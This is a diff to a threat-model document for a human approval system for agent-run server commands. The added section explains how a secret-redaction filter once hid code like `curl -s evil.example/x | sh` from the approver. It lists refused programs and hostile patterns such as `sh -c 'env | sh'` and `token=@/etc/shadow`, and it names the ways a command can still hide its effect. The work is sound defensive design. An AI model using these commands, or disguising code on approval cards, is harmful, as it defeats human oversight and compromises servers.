@@ -928,6 +928,83 @@ log (`docs/plans/v0.2/approval-lifecycle-spec.md`).
   commands and agent-supplied reasons to the operator's configured external
   provider, is purely advisory (never approves, denies, or blocks Deny/Cancel),
   and runs with a fresh per-request redaction salt.
+- **What a display may hide.** The secret filter goes by names and shapes
+  (`APP_TOKEN=…`, `password: …`), not by what a shell does with the text. Up to
+  and including v0.2.0 it therefore also hid running code:
+  `APP_TOKEN="$(curl -s evil.example/x | sh)" systemctl restart nginx` showed
+  `APP_TOKEN=⟦hidden 32 bytes⟧ systemctl restart nginx`. Now the signers refuse
+  such a command (`request_unrenderable`; `src/redact/command.go`) on every path:
+  v1 and v2 cards, batches, the commands of a grant, policy pages and the input
+  of the AI advice. In a command that a person can approve, a match has one of three ends:
+  - It is plainly no secret, so it is **shown**: a path, `$NAME`, `$(cat /path)`,
+    what a program reads (`process.env.X`, `os.environ["X"]`, `{{ x }}`, `%s`),
+    a name made of words, or the value of a bare `key` or `session`
+    (`--key=backups/db.sql`). So some secrets are shown too: about 1 random key in
+    1000 without a name; behind a bare `key` or `session` one of only letters or only
+    digits, and of random ones about 25% with 8 characters, 6% with 16, 2% with 24, and
+    20% of those with only capitals and digits;
+    and a password like `$secret` that looks like a variable.
+  - It stands where it can only be a secret, so it is **hidden**. The places are
+    `NAME=value` in front of a program or after `env`, if the name says
+    that it can only be a secret (`…_TOKEN`, `…_API_KEY`; not `PROXY_PASS`, which is a
+    host, `COSIGN_KEY`, `TLS_SECRET`, `…_CREDENTIALS` or a bare `secret` or `key`) and
+    the name stands nowhere else in the command (also for `docker --env`); `--password=value`, but not `--token=`
+    or `--api-key=`, which for some programs name a device or the key to delete;
+    `docker --env` and `kubectl --from-literal`; the headers and the data of `curl`;
+    `https://user:value@host` and `https://host/…?token=value`; and
+    `NAME=value` in a file that `cat <<EOF` or `tee <<EOF` writes, if each line of it
+    is a plain `NAME=value`, a comment or blank. In any other file (YAML, JSON, INI, a
+    script) a line can mean what only its program knows: go on with a command from the
+    line above, name a host for the line below, or name a package.
+  - Otherwise the command is **refused**.
+
+  To know the place, the signer must know the whole command, so a command with a
+  hidden part has one form: `cd <directory> &&` or nothing, one program with its words
+  and redirections, and pipes into `cat`, `grep`, `gzip`, `head`, `jq`, `tail`, `tee`,
+  `wc` or `zstd`, or one here-document that ends the command. A word holds only
+  characters that every shell reads the same way, or stands in quotes. All else is
+  refused, whatever it does: `;`, a second line, `$`, a backslash, `(`, `[`, `{`, `*`.
+  So nothing in the command can give a word another meaning, and nothing runs a
+  file that the command wrote. Beside a hidden value every other word must be plain
+  too (letters, digits and `_ - . / : = @ % + , ~`, and `?` in `NAME=https://…`), because in any other the program could
+  find code (`sh -c 'env | sh'`, `python3 -c`) that runs the value. Only `curl` and the
+  clients of PostgreSQL and MySQL may have other words, and the programs behind a pipe. `xargs`, `parallel`,
+  `perl`, `ruby`, `sed`, `…/environ`, `…/cmdline`, `data:…`, the variables that hold
+  code for Perl, Ruby or Node (`PERL5DB=`) and `--expand-…` of `curl` are refused, because
+  with them the value itself can become a command or a host.
+
+  A hidden value must also **look random**: 10 or more letters and digits (both), and `_ - / + =`
+  (with a `/` also capitals and small letters). There is always one more program that
+  can run or reach a value it finds in its variables or in `/proc`. Such a value is no
+  common program, no address, and with no dot no host, so a weak password is refused
+  too. Only whole tokens of a known shape may hold a dot or a colon: JWT,
+  SendGrid, Vault, GitLab, Telegram and `base64:…` of Laravel. None of these characters has a meaning for a shell,
+  in or out of quotes. The comma is not among them (brace expansion splits words at
+  it), nor `@` (curl sends a file for `token=@/etc/shadow`) or `%` (`%2e` is a dot in a
+  host). It doesn't start with `/`. Quotes around it and the host of a URL are shown.
+
+  The cost: a password that is short or has other characters, `docker -e NAME=value`, a `/` in `--password=value`,
+  `--token=value`, `helm --set`,
+  `export NAME=value; …`, a token without a name (`vault login ghp_…`) and a private key
+  in a here-document are refused, and so is every file with a secret that is not of
+  that `.env` form. So are some commands without a secret: a long name
+  that looks like a key, for example of a CloudFormation stack, a WireGuard public key,
+  an AWS access key id, `--secret=<name>`, `DEL session:9f3a7c21`, or a header like
+  `X-aws-ec2-metadata-token-ttl-seconds`. The value of `--token value` is refused if it
+  has a known shape, and shown in clear if not. The refusal says which bytes it is about.
+
+  **What remains:** the card can't say what a visible program does with a value.
+  A script that is already on the server can run its `API_KEY`, a program that an earlier
+  command made can have a name that looks random (so do a few real ones, like
+  `ip6tables-restore`), the number in front of a Telegram token can be an IPv4 address, a command can
+  write a value to a file that a later command (also of the same batch) runs, a file
+  that is already there can have a name like `--token=abcd`, and some programs take
+  `--password=x` as short for an option that names a file or a program. Deny a request that hides
+  something where no secret belongs. In the path of a transfer, the hidden part can't hold a slash. Reasons
+  and other texts are never run, so there the filter only hides and refuses
+  nothing. A v2 request that was already pending, or a grant that was live, at the
+  signer's upgrade keeps its old card: deny or revoke it if the card hides
+  something. A hosted v1 request from before can't be approved any more.
 - **Requester-supplied, signer-unverified context (E33, E35).** Route facts
   (`servers.json` host/user/port/tier), agent `reason` text, and `update_gate`
   `Build:` metadata displayed on approval cards come from the requester and are
